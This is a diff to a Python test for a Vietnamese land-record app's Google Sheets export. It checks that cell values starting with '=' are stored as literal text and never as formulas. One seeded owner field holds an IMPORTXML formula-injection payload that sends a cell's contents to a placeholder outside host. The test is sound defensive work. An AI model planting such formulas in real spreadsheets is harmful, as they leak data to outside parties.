@@ -99,14 +99,15 @@ def _seed_so(phien):
         ('1_3', '1', '20', True, False, {}),
         ('2_7', '2', '10', False, False, {'Ghi chú': 'tờ chung', 'Diện tích': '047'}),
         ('2_10', '2', '', False, True, {}),
-        ('3_1', '3', '', False, False, {'Lý do chưa thu': 'đi vắng'}),
-        ('9_1', '9', '', False, False, {}),                      # tờ không thôn nào khai → Chưa gán thôn
+        ('3_1', '3', '', False, False, {'Lý do chưa thu': 'đi vắng', 'Thông tin chủ': '=IMPORTXML("http://x.invalid/?q="&L2,"//a")',
+                                        'Ghi chú': '=1+1'}),    # chữ '=…' của sổ: ô chữ trên Sheet, không thành công thức (BM-9)
+        ('9_1', '9', '', False, False, {'Diện tích': '=2'}),     # tờ không thôn nào khai → Chưa gán thôn
         ('4_2', '4', None, False, False, {'Xã 3 cấp': 'X', 'Số thứ tự thửa đất (3 cấp)': '12'}),
     ])
     b = _xa(phien, 'Xã Hai', 'tinh_t/xa_so2')
     _so(phien, b, [('1_1', '1', '', False, False, {})])
     c = _xa(phien, 'Xã Ba', 'tinh_t/xa_so3')
-    phien.add(M.Thon(dia_ban_id=c.id, ten='Thôn Một', thu_tu=1, to_ban_do=[]))
+    phien.add(M.Thon(dia_ban_id=c.id, ten='=Thôn Một', thu_tu=1, to_ban_do=['5']))          # tên thôn '=…': ô chữ ở tab Tổng hợp
     _so(phien, c, [('5_1', '5', '', False, False, {'Thông tin chủ': 'Lê B'})])
     phien.commit()
     return a.id, b.id, c.id
@@ -127,6 +128,10 @@ def test_so_theo_doi_trung_python(cua, tmp_path, phien, url_thu):  # noqa: F811
     tong = kq['sheet']['Sổ theo dõi theo thôn — Xã Sổ Một']['Tổng hợp']['o']
     assert ['Thôn A', 4, 1, 1, 2, 0.5] in tong and ['Cả xã (mỗi thửa một lần)', 7, 1, 1, 5, 2 / 7] in tong
     assert ['Chưa gán thôn cũ', 4, 0, 1, 3, 0.25] in tong
+    # chữ '=…' (chủ, ghi chú, diện tích dạng chữ, tên thôn) đọc lại nguyên văn, không ô nào là công thức — cả hai bản
+    gia_tri = {v for s in kq['sheet'].values() for t in s['tab'] for d in s[t]['o'] for v in d if isinstance(v, str)}
+    assert {'=IMPORTXML("http://x.invalid/?q="&L2,"//a")', '=1+1', '=2', '=Thôn Một'} <= gia_tri
+    assert not [(t, s[t]['cong_thuc']) for s in kq['sheet'].values() for t in s['tab'] if s[t]['cong_thuc']]
 
 
 # ------------------------------------------------------------------------------------------------------------------------ phân loại
